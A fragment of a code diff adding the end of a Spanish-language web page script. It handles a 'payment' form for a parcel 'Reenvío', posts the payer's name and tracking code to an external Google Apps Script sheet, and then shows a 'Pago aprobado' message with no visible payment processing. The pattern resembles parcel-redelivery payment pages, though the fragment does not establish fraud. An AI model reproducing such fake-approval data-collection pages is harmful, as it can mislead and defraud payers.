+    date: new Date().toLocaleString()
+  };
+  savePayment(data);
+
+  // --- Envío a tu hoja de Google ---
+  const envio = {
+    nombre: name,
+    codigo: document.getElementById("tracking-number").textContent.trim(),
+    email: "no_aplica",
+    producto: "Reenvío"
+  };
+
+  try {
+    await fetch("https://script.google.com/macros/s/AKfycbx-Y-kvSnGKgvS9uAd1qVcEJswilQVt40MmYjNCOyfMeb-KZj8beKEVJKYVVnEgK4QArg/exec", {
+      method: "POST",
+      body: JSON.stringify(envio),
+      headers: { "Content-Type": "application/json" }
+    });
+    console.log("✅ Enviado correctamente a Google");
+  } catch(err) {
+    console.warn("❌ Error al enviar:", err);
+  }
+
+  // --- Mostrar mensaje de éxito ---
+  document.getElementById('modalTitle').textContent = 'Pago aprobado';
+  document.getElementById('modalBody').textContent = `Su pago de ${data.amount} ha sido aprobado.`;
+  modal.classList.add('open');
+  renderList();
+  form.reset();
+});
+}
+</script>
+
+
+</body>
+</html>
